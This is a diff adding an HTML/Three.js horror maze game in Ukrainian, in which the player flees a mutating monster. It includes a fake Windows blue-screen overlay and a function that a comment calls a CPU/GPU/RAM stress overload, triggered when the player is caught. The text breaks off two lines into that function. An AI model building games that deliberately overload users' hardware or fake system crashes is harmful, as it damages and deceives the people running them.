@@ -1,0 +1,898 @@
+<!-- ... existing code ... -->
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ЄГОР: 3D Horror Maze</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Creepster&family=Share+Tech+Mono&family=Inter:wght@400;700;900&display=swap');
+
+        body, html {
+            margin: 0;
+            padding: 0;
+            width: 100%;
+            height: 100%;
+            overflow: hidden;
+            background-color: #000;
+            font-family: 'Inter', sans-serif;
+            user-select: none;
+        }
+
+        #canvas-container {
+            width: 100%;
+            height: 100%;
+            position: absolute;
+            top: 0;
+            left: 0;
+            z-index: 1;
+        }
+
+        /* Fixed Visual Vignette & Noise */
+        .vignette {
+            position: absolute;
+            inset: 0;
+            background: radial-gradient(circle, transparent 40%, rgba(0,0,0,0.95) 90%);
+            pointer-events: none;
+            z-index: 5;
+        }
+
+        /* Glitch Animation */
+        .glitch-title {
+            font-family: 'Creepster', cursive;
+            letter-spacing: 4px;
+            text-shadow: 0 0 20px rgba(239, 68, 68, 0.8), 3px 3px 0px #000;
+            animation: glitch-anim 2s infinite alternate;
+        }
+
+        @keyframes glitch-anim {
+            0% { transform: translate(0); }
+            20% { transform: translate(-2px, 2px); }
+            40% { transform: translate(-2px, -2px); }
+            60% { transform: translate(2px, 2px); }
+            80% { transform: translate(2px, -2px); }
+            100% { transform: translate(0); }
+        }
+
+        /* Heavy Screen Shake for Defeat */
+        .crazy-shake {
+            animation: shake 0.05s infinite;
+        }
+
+        @keyframes shake {
+            0% { transform: translate(0, 0) rotate(0deg); filter: invert(0); }
+            25% { transform: translate(-10px, 15px) rotate(-2deg); filter: invert(1); }
+            50% { transform: translate(15px, -10px) rotate(2deg); }
+            75% { transform: translate(-15px, -15px) rotate(-1deg); filter: invert(0.8); }
+            100% { transform: translate(10px, 10px) rotate(1deg); }
+        }
+
+        /* UI Overlays & Modals */
+        .ui-panel {
+            background: rgba(10, 10, 12, 0.92);
+            border: 1px solid rgba(239, 68, 68, 0.4);
+            box-shadow: 0 0 30px rgba(0,0,0,0.9), inset 0 0 15px rgba(239, 68, 68, 0.15);
+            backdrop-filter: blur(8px);
+        }
+
+        .btn-horror {
+            background: linear-gradient(180deg, #1f0505 0%, #0a0101 100%);
+            border: 1px solid #7f1d1d;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.5);
+            transition: all 0.2s ease;
+        }
+        .btn-horror:hover {
+            background: linear-gradient(180deg, #991b1b 0%, #450a0a 100%);
+            border-color: #ef4444;
+            box-shadow: 0 0 20px rgba(239, 68, 68, 0.6);
+            transform: translateY(-2px);
+        }
+        .btn-horror:active {
+            transform: translateY(1px);
+        }
+    </style>
+</head>
+<body class="bg-black text-white select-none">
+
+    <div id="canvas-container"></div>
+    <div class="vignette"></div>
+
+    <!-- MAIN MENU OVERLAY -->
+    <div id="main-menu" class="fixed inset-0 bg-black/90 flex flex-col items-center justify-center z-50 p-4">
+        <!-- Background Ambient Glow -->
+        <div class="absolute w-80 h-80 bg-red-900/20 rounded-full blur-3xl pointer-events-none"></div>
+
+        <div class="ui-panel max-w-md w-full p-8 rounded-2xl flex flex-col items-center text-center relative z-10">
+            <h1 class="text-6xl md:text-7xl font-black text-red-600 mb-1 glitch-title">
+                ЄГОР 3D
+            </h1>
+            <p class="text-xs text-gray-400 mb-8 uppercase tracking-widest border-b border-red-900/50 pb-3 w-full">
+                Horror Survival Experience (DEMO)
+            </p>
+
+            <!-- Main Menu Primary Buttons -->
+            <div id="menu-primary" class="flex flex-col gap-4 w-full">
+                <button id="btn-demo-mode" class="btn-horror py-4 px-6 text-xl font-bold text-red-100 rounded-xl tracking-wider uppercase cursor-pointer">
+                    🎮 Грати DEMO
+                </button>
+                <button id="btn-download-pc" class="btn-horror py-3 px-6 text-sm font-semibold text-gray-300 rounded-xl tracking-wider uppercase cursor-pointer opacity-80 hover:opacity-100">
+                    💻 Скачати на ПК
+                </button>
+            </div>
+
+            <!-- Submenu (After DEMO clicked) -->
+            <div id="menu-sub" class="hidden flex-col gap-4 w-full">
+                <button id="btn-start-game" class="btn-horror py-4 px-6 text-xl font-bold text-green-400 border-green-800 hover:border-green-500 rounded-xl tracking-wider uppercase cursor-pointer">
+                    ▶ Почати Гру
+                </button>
+                <button id="btn-video-settings" class="btn-horror py-3 px-6 text-sm font-semibold text-gray-300 rounded-xl tracking-wider uppercase cursor-pointer">
+                    ⚙ Налаштування Відео
+                </button>
+                <button id="btn-back-to-main" class="py-2 text-xs text-gray-500 hover:text-gray-300 transition cursor-pointer">
+                    ← Повернутися назад
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- STYLED CUSTOM MODAL -->
+    <div id="custom-modal" class="fixed inset-0 bg-black/85 backdrop-blur-md flex items-center justify-center z-50 hidden p-4">
+        <div class="ui-panel max-w-sm w-full p-6 rounded-xl text-center shadow-2xl relative border-red-600/80">
+            <div class="text-4xl mb-3 text-red-500">⚠️</div>
+            <h3 id="modal-title" class="text-lg font-bold text-red-500 mb-2 uppercase tracking-wide">ПОМИЛКА ДОСТУПУ</h3>
+            <p id="modal-message" class="text-gray-300 text-xs md:text-sm mb-6 leading-relaxed"></p>
+            <button id="modal-close-btn" class="btn-horror w-full py-2.5 text-sm font-bold text-white rounded-lg cursor-pointer">
+                ЗРОЗУМІЛО
+            </button>
+        </div>
+    </div>
+
+    <!-- HUD OVERLAY -->
+    <div id="hud-layer" class="fixed inset-0 pointer-events-none flex flex-col justify-between p-6 z-20 hidden">
+        <!-- Top Status Bar -->
+        <div class="flex justify-between items-start w-full">
+            <div class="ui-panel px-4 py-2 rounded-lg flex items-center gap-3">
+                <span class="text-xs text-gray-400 uppercase font-mono">Ліхтарик:</span>
+                <span id="flashlight-state" class="text-xs font-bold text-green-400 font-mono">УВІМК [F]</span>
+            </div>
+            <div class="ui-panel px-4 py-2 rounded-lg flex items-center gap-3">
+                <span class="text-xs text-gray-400 uppercase font-mono">Стан:</span>
+                <span id="sanity-state" class="text-xs font-bold text-gray-200 font-mono">Спокійний</span>
+            </div>
+        </div>
+
+        <!-- Warning Subtitle -->
+        <div class="text-center w-full my-auto">
+            <p id="warning-text" class="text-red-500 font-bold text-lg md:text-2xl tracking-widest opacity-0 transition-opacity duration-300 drop-shadow-[0_2px_10px_rgba(255,0,0,0.8)] font-mono"></p>
+        </div>
+
+        <!-- Bottom Controls & Stamina -->
+        <div class="flex flex-col md:flex-row justify-between items-end gap-4 w-full">
+            <div class="ui-panel px-4 py-3 rounded-lg text-xs font-mono text-gray-400 space-y-1">
+                <p><span class="text-red-400 font-bold">W, A, S, D</span> — Рух</p>
+                <p><span class="text-red-400 font-bold">SHIFT</span> — Біг</p>
+                <p><span class="text-red-400 font-bold">F</span> — Увімк/Вимк ліхтарик</p>
+            </div>
+
+            <!-- Stamina Bar Container -->
+            <div class="ui-panel p-4 rounded-xl w-full max-w-xs">
+                <div class="flex justify-between text-xs font-mono text-gray-300 mb-1.5">
+                    <span>СТАМІНА</span>
+                    <span id="stamina-val">100%</span>
+                </div>
+                <div class="w-full bg-gray-950 h-3 rounded-full overflow-hidden p-0.5 border border-gray-800">
+                    <div id="stamina-bar" class="bg-emerald-500 h-full w-full rounded-full transition-all duration-75"></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- FAKE BSOD & EXTREME HARDWARE CRASH SCREEN -->
+    <div id="bsod-screen" class="fixed inset-0 bg-[#0078d7] text-white font-mono p-8 md:p-16 flex flex-col justify-between z-[100] hidden select-none overflow-hidden">
+        <div class="max-w-4xl">
+            <div class="text-7xl md:text-9xl font-light mb-6">:(</div>
+            <h1 class="text-xl md:text-3xl font-normal leading-relaxed mb-6">
+                На вашому пристрої виникла критична помилка через мутацію Єгора. Необхідно негайне перезавантаження.
+            </h1>
+            <div class="text-xl md:text-2xl font-light mb-8">
+                Стрімкий збій системних ресурсів: <span id="bsod-percentage">0</span>%
+            </div>
+
+            <div class="flex items-center gap-6 mt-6 bg-blue-800/40 p-4 rounded-lg border border-blue-400/30">
+                <div class="w-24 h-24 bg-white p-2 flex-shrink-0 flex items-center justify-center">
+                    <div class="text-black font-extrabold text-center text-xs">
+                        FATAL SYSTEM OVERLOAD
+                    </div>
+                </div>
+                <div class="text-xs md:text-sm space-y-1 text-blue-100">
+                    <p>Код помилки: <span class="font-bold text-white">EGOR_HARDWARE_MELTDOWN</span></p>
+                    <p>Причина: <span class="font-bold text-yellow-300">CPU/GPU/RAM OVERFLOW EXTREME</span></p>
+                    <p class="text-red-300 font-bold mt-1">СТАН: Процесор та відеокарта працюють на 100% потужності...</p>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- VICTORY OVERLAY -->
+    <div id="victory-screen" class="fixed inset-0 bg-black/95 flex flex-col items-center justify-center z-50 p-6 text-center hidden">
+        <div class="ui-panel p-8 rounded-2xl max-w-md w-full border-green-600">
+            <h1 class="text-5xl font-extrabold text-green-500 mb-3 tracking-wider">ТИ ВТІК!</h1>
+            <p class="text-gray-300 text-sm mb-6">Ви змогли вийти з лабіринту до того, як Єгор поглинув вас у темряву.</p>
+            <button id="victory-restart-btn" class="btn-horror w-full py-3 bg-green-900 border-green-600 text-green-100 font-bold rounded-xl cursor-pointer">
+                ГРАТИ ЗНОВУ
+            </button>
+        </div>
+    </div>
+
+    <script>
+        // --- SOUND SYSTEM ---
+        class SoundSystem {
+            constructor() {
+                this.ctx = null;
+            }
+            init() {
+                if (!this.ctx) {
+                    this.ctx = new (window.AudioContext || window.webkitAudioContext)();
+                }
+            }
+            playStep() {
+                if (!this.ctx) return;
+                let osc = this.ctx.createOscillator();
+                let gain = this.ctx.createGain();
+                osc.type = 'triangle';
+                osc.frequency.setValueAtTime(70 + Math.random() * 30, this.ctx.currentTime);
+                gain.gain.setValueAtTime(0.04, this.ctx.currentTime);
+                gain.gain.exponentialRampToValueAtTime(0.001, this.ctx.currentTime + 0.08);
+                osc.connect(gain);
+                gain.connect(this.ctx.destination);
+                osc.start();
+                osc.stop(this.ctx.currentTime + 0.08);
+            }
+            playFlashlightClick() {
+                if (!this.ctx) return;
+                let osc = this.ctx.createOscillator();
+                let gain = this.ctx.createGain();
+                osc.type = 'square';
+                osc.frequency.setValueAtTime(900, this.ctx.currentTime);
+                gain.gain.setValueAtTime(0.05, this.ctx.currentTime);
+                gain.gain.exponentialRampToValueAtTime(0.001, this.ctx.currentTime + 0.04);
+                osc.connect(gain);
+                gain.connect(this.ctx.destination);
+                osc.start();
+                osc.stop(this.ctx.currentTime + 0.04);
+            }
+            playScaryScream() {
+                if (!this.ctx) return;
+                let osc = this.ctx.createOscillator();
+                let gain = this.ctx.createGain();
+                osc.type = 'sawtooth';
+                osc.frequency.setValueAtTime(120, this.ctx.currentTime);
+                osc.frequency.exponentialRampToValueAtTime(700, this.ctx.currentTime + 0.3);
+                osc.frequency.exponentialRampToValueAtTime(40, this.ctx.currentTime + 1.2);
+                gain.gain.setValueAtTime(0.4, this.ctx.currentTime);
+                gain.gain.exponentialRampToValueAtTime(0.01, this.ctx.currentTime + 1.2);
+                osc.connect(gain);
+                gain.connect(this.ctx.destination);
+                osc.start();
+                osc.stop(this.ctx.currentTime + 1.2);
+            }
+            playRoar() {
+                if (!this.ctx) return;
+                let osc = this.ctx.createOscillator();
+                let gain = this.ctx.createGain();
+                osc.type = 'sawtooth';
+                osc.frequency.setValueAtTime(50, this.ctx.currentTime);
+                osc.frequency.linearRampToValueAtTime(30, this.ctx.currentTime + 1.5);
+                gain.gain.setValueAtTime(0.5, this.ctx.currentTime);
+                gain.gain.exponentialRampToValueAtTime(0.001, this.ctx.currentTime + 1.5);
+                osc.connect(gain);
+                gain.connect(this.ctx.destination);
+                osc.start();
+                osc.stop(this.ctx.currentTime + 1.5);
+            }
+        }
+
+        const soundSystem = new SoundSystem();
+
+        // --- MAZE GENERATOR ---
+        const MAZE_SIZE = 21; 
+        const CELL_SIZE = 6;
+        let maze = [];
+
+        function generateMaze(size) {
+            let grid = Array(size).fill(null).map(() => Array(size).fill(1));
+            function walk(x, y) {
+                grid[y][x] = 0;
+                let dirs = [[0, -2], [0, 2], [-2, 0], [2, 0]].sort(() => Math.random() - 0.5);
+                for (let [dx, dy] of dirs) {
+                    let nx = x + dx, ny = y + dy;
+                    if (nx > 0 && nx < size - 1 && ny > 0 && ny < size - 1 && grid[ny][nx] === 1) {
+                        grid[y + dy / 2][x + dx / 2] = 0;
+                        walk(nx, ny);
+                    }
+                }
+            }
+            walk(1, 1);
+            grid[size - 2][size - 2] = 0;
+            return grid;
+        }
+
+        // --- THREE.JS & GAME STATE ---
+        let scene, camera, renderer;
+        let flashlight, ambientLight;
+        let player = {
+            pos: new THREE.Vector3(CELL_SIZE * 1.5, 1.6, CELL_SIZE * 1.5),
+            rotY: 0, rotX: 0,
+            stamina: 100,
+            flashlightOn: true,
+            flickerTimer: 0
+        };
+
+        let egor = {
+            mesh: null, humanGroup: null, monsterGroup: null,
+            state: 'stalking', mutationProgress: 0, stalkTimer: 0, speed: 4.0
+        };
+
+        let exitMesh;
+        let moveState = { forward: false, backward: false, left: false, right: false, sprint: false };
+        let gameActive = false;
+        let isGameOver = false;
+        let clock = new THREE.Clock();
+        let stepSoundTimer = 0;
+
+        // --- MODAL & MENU HANDLERS ---
+        function showModal(title, message) {
+            document.getElementById('modal-title').textContent = title;
+            document.getElementById('modal-message').textContent = message;
+            document.getElementById('custom-modal').classList.remove('hidden');
+        }
+
+        function requestFullScreenMode() {
+            const elem = document.documentElement;
+            if (elem.requestFullscreen) {
+                elem.requestFullscreen().catch(() => {});
+            } else if (elem.webkitRequestFullscreen) {
+                elem.webkitRequestFullscreen();
+            } else if (elem.msRequestFullscreen) {
+                elem.msRequestFullscreen();
+            }
+        }
+
+        function setupMenuHandlers() {
+            const btnDemo = document.getElementById('btn-demo-mode');
+            const btnDownload = document.getElementById('btn-download-pc');
+            const btnVideo = document.getElementById('btn-video-settings');
+            const btnStart = document.getElementById('btn-start-game');
+            const btnBack = document.getElementById('btn-back-to-main');
+            const modalClose = document.getElementById('modal-close-btn');
+
+            const menuPrimary = document.getElementById('menu-primary');
+            const menuSub = document.getElementById('menu-sub');
+
+            btnDemo.addEventListener('click', () => {
+                soundSystem.init();
+                menuPrimary.classList.add('hidden');
+                menuSub.classList.remove('hidden');
+                menuSub.classList.add('flex');
+            });
+
+            btnBack.addEventListener('click', () => {
+                menuSub.classList.add('hidden');
+                menuSub.classList.remove('flex');
+                menuPrimary.classList.remove('hidden');
+            });
+
+            btnDownload.addEventListener('click', () => {
+                showModal('СКАЧУВАННЯ ЗАКРИТО', 'Помилка! FULL версія гри ще не доступна для завантаження.');
+            });
+
+            btnVideo.addEventListener('click', () => {
+                showModal('ОБМЕЖЕННЯ ГРАФІКИ', 'Покращення графіки та ультра-налаштування доступні тільки у FULL версії!');
+            });
+
+            modalClose.addEventListener('click', () => {
+                document.getElementById('custom-modal').classList.add('hidden');
+            });
+
+            btnStart.addEventListener('click', () => {
+                requestFullScreenMode();
+                document.getElementById('main-menu').classList.add('hidden');
+                document.getElementById('hud-layer').classList.remove('hidden');
+                startGame();
+            });
+
+            document.getElementById('victory-restart-btn').addEventListener('click', () => {
+                requestFullScreenMode();
+                document.getElementById('victory-screen').classList.add('hidden');
+                startGame();
+            });
+        }
+
+        // Texture Generators
+        function createWallTexture() {
+            const canvas = document.createElement('canvas');
+            canvas.width = 256; canvas.height = 256;
+            const ctx = canvas.getContext('2d');
+            ctx.fillStyle = '#111116'; ctx.fillRect(0, 0, 256, 256);
+            ctx.strokeStyle = '#22222e'; ctx.lineWidth = 4;
+            for(let i=0; i<256; i+=32) {
+                ctx.beginPath(); ctx.moveTo(0, i); ctx.lineTo(256, i); ctx.stroke();
+                ctx.beginPath(); ctx.moveTo(i, 0); ctx.lineTo(i, 256); ctx.stroke();
+            }
+            return new THREE.CanvasTexture(canvas);
+        }
+
+        function createFloorTexture() {
+            const canvas = document.createElement('canvas');
+            canvas.width = 256; canvas.height = 256;
+            const ctx = canvas.getContext('2d');
+            ctx.fillStyle = '#09090b'; ctx.fillRect(0, 0, 256, 256);
+            ctx.fillStyle = '#181820';
+            for(let i=0; i<150; i++) {
+                ctx.fillRect(Math.random()*256, Math.random()*256, 3, 3);
+            }
+            return new THREE.CanvasTexture(canvas);
+        }
+
+        // --- INIT THREE.JS ---
+        function initScene() {
+            const container = document.getElementById('canvas-container');
+            container.innerHTML = '';
+
+            scene = new THREE.Scene();
+            scene.fog = new THREE.FogExp2(0x000000, 0.12);
+
+            camera = new THREE.PerspectiveCamera(75, window.innerWidth / window.innerHeight, 0.1, 100);
+            
+            renderer = new THREE.WebGLRenderer({ antialias: true });
+            renderer.setSize(window.innerWidth, window.innerHeight);
+            renderer.setPixelRatio(Math.min(window.devicePixelRatio, 2));
+            renderer.shadowMap.enabled = true;
+            renderer.shadowMap.type = THREE.PCFSoftShadowMap;
+            container.appendChild(renderer.domElement);
+
+            ambientLight = new THREE.AmbientLight(0x040406, 0.3);
+            scene.add(ambientLight);
+
+            flashlight = new THREE.SpotLight(0xffffff, 2.8, 26, Math.PI / 5.5, 0.4, 1);
+            flashlight.castShadow = true;
+            scene.add(flashlight);
+            scene.add(flashlight.target);
+
+            maze = generateMaze(MAZE_SIZE);
+            buildMaze3D();
+            createEgor();
+            createExit();
+
+            player.pos.set(CELL_SIZE * 1.5, 1.6, CELL_SIZE * 1.5);
+            camera.position.copy(player.pos);
+
+            window.addEventListener('resize', onWindowResize);
+        }
+
+        function buildMaze3D() {
+            const wallTex = createWallTexture();
+            wallTex.wrapS = wallTex.wrapT = THREE.RepeatWrapping;
+            wallTex.repeat.set(1, 2);
+
+            const floorTex = createFloorTexture();
+            floorTex.wrapS = floorTex.wrapT = THREE.RepeatWrapping;
+            floorTex.repeat.set(MAZE_SIZE, MAZE_SIZE);
+
+            const wallMat = new THREE.MeshStandardMaterial({ map: wallTex, roughness: 0.9 });
+            const floorMat = new THREE.MeshStandardMaterial({ map: floorTex, roughness: 0.8 });
+            const ceilingMat = new THREE.MeshStandardMaterial({ color: 0x030303, roughness: 1 });
+
+            const wallGeo = new THREE.BoxGeometry(CELL_SIZE, 4, CELL_SIZE);
+
+            for (let r = 0; r < MAZE_SIZE; r++) {
+                for (let c = 0; c < MAZE_SIZE; c++) {
+                    if (maze[r][c] === 1) {
+                        const wall = new THREE.Mesh(wallGeo, wallMat);
+                        wall.position.set(c * CELL_SIZE + CELL_SIZE/2, 2, r * CELL_SIZE + CELL_SIZE/2);
+                        wall.receiveShadow = wall.castShadow = true;
+                        scene.add(wall);
+                    }
+                }
+            }
+
+            const totalSize = MAZE_SIZE * CELL_SIZE;
+            const floorGeo = new THREE.PlaneGeometry(totalSize, totalSize);
+            
+            const floor = new THREE.Mesh(floorGeo, floorMat);
+            floor.rotation.x = -Math.PI / 2;
+            floor.position.set(totalSize / 2, 0, totalSize / 2);
+            floor.receiveShadow = true;
+            scene.add(floor);
+
+            const ceiling = new THREE.Mesh(floorGeo, ceilingMat);
+            ceiling.rotation.x = Math.PI / 2;
+            ceiling.position.set(totalSize / 2, 4, totalSize / 2);
+            scene.add(ceiling);
+        }
+
+        function createEgor() {
+            egor.mesh = new THREE.Group();
+
+            // 1. Human Form
+            egor.humanGroup = new THREE.Group();
+            const body = new THREE.Mesh(new THREE.CylinderGeometry(0.3, 0.3, 1.4, 8), new THREE.MeshStandardMaterial({ color: 0x1e293b }));
+            body.position.y = 0.7;
+            egor.humanGroup.add(body);
+
+            const head = new THREE.Mesh(new THREE.SphereGeometry(0.22, 16, 16), new THREE.MeshStandardMaterial({ color: 0xd1b094 }));
+            head.position.y = 1.6;
+            egor.humanGroup.add(head);
+
+            // Name Tag Floating
+            const canvas = document.createElement('canvas');
+            canvas.width = 128; canvas.height = 64;
+            const ctx = canvas.getContext('2d');
+            ctx.fillStyle = '#ef4444';
+            ctx.font = 'Bold 28px Courier New';
+            ctx.textAlign = 'center';
+            ctx.fillText('ЄГОР', 64, 40);
+            const nameSprite = new THREE.Sprite(new THREE.SpriteMaterial({ map: new THREE.CanvasTexture(canvas) }));
+            nameSprite.position.set(0, 2.1, 0);
+            nameSprite.scale.set(1.2, 0.6, 1);
+            egor.humanGroup.add(nameSprite);
+
+            // 2. Mutated Form
+            egor.monsterGroup = new THREE.Group();
+            const monsterMat = new THREE.MeshStandardMaterial({ color: 0x050505, roughness: 0.2, metalness: 0.8 });
+            
+            const mBody = new THREE.Mesh(new THREE.CylinderGeometry(0.15, 0.35, 3.4, 8), monsterMat);
+            mBody.position.y = 1.7;
+            egor.monsterGroup.add(mBody);
+
+            const mHead = new THREE.Mesh(new THREE.BoxGeometry(0.4, 0.6, 0.4), monsterMat);
+            mHead.position.y = 3.5;
+            egor.monsterGroup.add(mHead);
+
+            const eyeMat = new THREE.MeshBasicMaterial({ color: 0xff0000 });
+            const eyeL = new THREE.Mesh(new THREE.SphereGeometry(0.05, 8, 8), eyeMat);
+            eyeL.position.set(-0.1, 3.6, 0.21);
+            const eyeR = new THREE.Mesh(new THREE.SphereGeometry(0.05, 8, 8), eyeMat);
+            eyeR.position.set(0.1, 3.6, 0.21);
+            egor.monsterGroup.add(eyeL);
+            egor.monsterGroup.add(eyeR);
+
+            egor.monsterGroup.visible = false;
+            egor.mesh.add(egor.humanGroup);
+            egor.mesh.add(egor.monsterGroup);
+            scene.add(egor.mesh);
+
+            teleportEgorStalking();
+        }
+
+        function createExit() {
+            const x = (MAZE_SIZE - 2) * CELL_SIZE + CELL_SIZE/2;
+            const z = (MAZE_SIZE - 2) * CELL_SIZE + CELL_SIZE/2;
+            exitMesh = new THREE.Mesh(
+                new THREE.BoxGeometry(2, 3.5, 0.2),
+                new THREE.MeshBasicMaterial({ color: 0x10b981, wireframe: true })
+            );
+            exitMesh.position.set(x, 1.75, z);
+            scene.add(exitMesh);
+
+            const exitLight = new THREE.PointLight(0x10b981, 2.5, 10);
+            exitLight.position.set(x, 2, z);
+            scene.add(exitLight);
+        }
+
+        function teleportEgorStalking() {
+            let validCells = [];
+            for(let r=1; r<MAZE_SIZE-1; r++) {
+                for(let c=1; c<MAZE_SIZE-1; c++) {
+                    if(maze[r][c] === 0) {
+                        let cellPos = new THREE.Vector3(c*CELL_SIZE + CELL_SIZE/2, 0, r*CELL_SIZE + CELL_SIZE/2);
+                        if(cellPos.distanceTo(player.pos) > 12) validCells.push(cellPos);
+                    }
+                }
+            }
+            if(validCells.length > 0) {
+                egor.mesh.position.copy(validCells[Math.floor(Math.random() * validCells.length)]);
+            }
+        }
+
+        // --- CONTROLS ---
+        function setupControls() {
+            document.addEventListener('keydown', (e) => {
+                if(!gameActive) return;
+                switch(e.code) {
+                    case 'KeyW': moveState.forward = true; break;
+                    case 'KeyS': moveState.backward = true; break;
+                    case 'KeyA': moveState.left = true; break;
+                    case 'KeyD': moveState.right = true; break;
+                    case 'ShiftLeft': case 'ShiftRight': moveState.sprint = true; break;
+                    case 'KeyF': toggleFlashlight(); break;
+                }
+            });
+
+            document.addEventListener('keyup', (e) => {
+                switch(e.code) {
+                    case 'KeyW': moveState.forward = false; break;
+                    case 'KeyS': moveState.backward = false; break;
+                    case 'KeyA': moveState.left = false; break;
+                    case 'KeyD': moveState.right = false; break;
+                    case 'ShiftLeft': case 'ShiftRight': moveState.sprint = false; break;
+                }
+            });
+
+            document.addEventListener('mousemove', (e) => {
+                if (document.pointerLockElement === document.body) {
+                    player.rotY -= e.movementX * 0.0025;
+                    player.rotX -= e.movementY * 0.0025;
+                    player.rotX = Math.max(-Math.PI / 2.2, Math.min(Math.PI / 2.2, player.rotX));
+                }
+            });
+
+            document.addEventListener('click', () => {
+                if (gameActive && document.pointerLockElement !== document.body) {
+                    document.body.requestPointerLock();
+                }
+            });
+        }
+
+        function toggleFlashlight() {
+            player.flashlightOn = !player.flashlightOn;
+            flashlight.visible = player.flashlightOn;
+            soundSystem.playFlashlightClick();
+            
+            const stateEl = document.getElementById('flashlight-state');
+            stateEl.textContent = player.flashlightOn ? 'УВІМК [F]' : 'ВИМК [F]';
+            stateEl.className = player.flashlightOn ? 'text-xs font-bold text-green-400 font-mono' : 'text-xs font-bold text-gray-500 font-mono';
+        }
+
+        function startGame() {
+            soundSystem.init();
+            try {
+                document.body.requestPointerLock();
+            } catch(e) {}
+
+            isGameOver = false;
+            egor.state = 'stalking';
+            egor.stalkTimer = 0;
+            egor.mutationProgress = 0;
+            egor.humanGroup.visible = true;
+            egor.monsterGroup.visible = false;
+
+            document.getElementById('warning-text').style.opacity = 0;
+            document.getElementById('sanity-state').textContent = 'Спокійний';
+            document.getElementById('sanity-state').className = 'text-xs font-bold text-gray-200 font-mono';
+
+            initScene();
+            gameActive = true;
+        }
+
+        function checkCollision(newPos) {
+            const radius = 0.4;
+            const r = Math.floor(newPos.z / CELL_SIZE);
+            const c = Math.floor(newPos.x / CELL_SIZE);
+
+            for (let dr = -1; dr <= 1; dr++) {
+                for (let dc = -1; dc <= 1; dc++) {
+                    const nr = r + dr, nc = c + dc;
+                    if (nr >= 0 && nr < MAZE_SIZE && nc >= 0 && nc < MAZE_SIZE && maze[nr][nc] === 1) {
+                        const minX = nc * CELL_SIZE, maxX = minX + CELL_SIZE;
+                        const minZ = nr * CELL_SIZE, maxZ = minZ + CELL_SIZE;
+                        const closestX = Math.max(minX, Math.min(newPos.x, maxX));
+                        const closestZ = Math.max(minZ, Math.min(newPos.z, maxZ));
+                        const distX = newPos.x - closestX, distZ = newPos.z - closestZ;
+                        if ((distX * distX) + (distZ * distZ) < (radius * radius)) return true;
+                    }
+                }
+            }
+            return false;
+        }
+
+        function updatePlayer(delta) {
+            let isMoving = moveState.forward || moveState.backward || moveState.left || moveState.right;
+            let canSprint = moveState.sprint && isMoving && player.stamina > 0;
+            let currentSpeed = canSprint ? 6.5 : 3.5;
+
+            player.stamina = canSprint ? Math.max(0, player.stamina - delta * 32) : Math.min(100, player.stamina + delta * 16);
+
+            const staminaBar = document.getElementById('stamina-bar');
+            document.getElementById('stamina-val').textContent = Math.round(player.stamina) + '%';
+            staminaBar.style.width = player.stamina + '%';
+
+            let moveDir = new THREE.Vector3();
+            if (moveState.forward) moveDir.z -= 1;
+            if (moveState.backward) moveDir.z += 1;
+            if (moveState.left) moveDir.x -= 1;
+            if (moveState.right) moveDir.x += 1;
+            moveDir.normalize().applyAxisAngle(new THREE.Vector3(0, 1, 0), player.rotY);
+
+            let moveStep = moveDir.multiplyScalar(currentSpeed * delta);
+            let nextPos = player.pos.clone().add(moveStep);
+            
+            if (!checkCollision(new THREE.Vector3(nextPos.x, player.pos.y, player.pos.z))) player.pos.x = nextPos.x;
+            if (!checkCollision(new THREE.Vector3(player.pos.x, player.pos.y, nextPos.z))) player.pos.z = nextPos.z;
+
+            camera.position.copy(player.pos);
+            if (isMoving) {
+                stepSoundTimer += delta * (canSprint ? 2.2 : 1.4);
+                camera.position.y = player.pos.y + Math.sin(stepSoundTimer * 8) * 0.08;
+                if(Math.sin(stepSoundTimer * 8) < -0.9) soundSystem.playStep();
+            }
+
+            const euler = new THREE.Euler(player.rotX, player.rotY, 0, 'YXZ');
+            camera.quaternion.setFromEuler(euler);
+
+            flashlight.position.copy(camera.position);
+            const forward = new THREE.Vector3(0, 0, -1).applyQuaternion(camera.quaternion);
+            flashlight.target.position.copy(camera.position).add(forward);
+
+            if (player.flashlightOn) {
+                flashlight.intensity = (Math.random() < 0.03 || (egor.state === 'chasing' && Math.random() < 0.08)) ? Math.random() * 0.4 : 2.8;
+            }
+        }
+
+        function updateEgor(delta) {
+            if (isGameOver) return;
+            egor.stalkTimer += delta;
+            let distToPlayer = egor.mesh.position.distanceTo(player.pos);
+            egor.mesh.lookAt(player.pos.x, egor.mesh.position.y, player.pos.z);
+
+            // Immediate touch check in any state if monster is right next to player
+            if (distToPlayer <= 2.2) {
+                isGameOver = true;
+                triggerExtremeHardCrash();
+                return;
+            }
+
+            if (egor.state === 'stalking') {
+                if (distToPlayer < 8 || egor.stalkTimer > 20) {
+                    egor.state = 'mutating';
+                    soundSystem.playScaryScream();
+                    document.getElementById('warning-text').textContent = 'УВАГА! ЄГОР МУТУЄ!';
+                    document.getElementById('warning-text').style.opacity = 1;
+                }
+            } else if (egor.state === 'mutating') {
+                egor.mutationProgress += delta * 1.5;
+                egor.humanGroup.visible = false;
+                egor.monsterGroup.visible = true;
+                egor.monsterGroup.scale.set(1, egor.mutationProgress, 1);
+
+                if (egor.mutationProgress >= 1) {
+                    egor.state = 'chasing';
+                    soundSystem.playRoar();
+                    document.getElementById('warning-text').textContent = 'ВІН ІДЕ ЗА ТОБОЮ!';
+                    document.getElementById('sanity-state').textContent = 'ПАНІКА!';
+                    document.getElementById('sanity-state').className = 'text-xs font-bold text-red-500 font-mono glitch-title';
+                }
+            } else if (egor.state === 'chasing') {
+                let dir = new THREE.Vector3().subVectors(player.pos, egor.mesh.position);
+                dir.y = 0; dir.normalize();
+                egor.mesh.position.add(dir.multiplyScalar(egor.speed * delta));
+
+                if (distToPlayer <= 2.5) {
+                    isGameOver = true;
+                    triggerExtremeHardCrash();
+                    return;
+                }
+            }
+
+            if (exitMesh && player.pos.distanceTo(exitMesh.position) < 2.0) {
+                gameActive = false;
+                if (document.exitPointerLock) document.exitPointerLock();
+                document.getElementById('victory-screen').classList.remove('hidden');
+            }
+        }
+
+        // --- EXTREME HARDWARE CRASH (CPU + GPU + RAM STRESS OVERLOAD) ---
+        function triggerExtremeHardCrash() {
+            gameActive = false;
+            if (document.exitPointerLock) document.exitPointerLock();
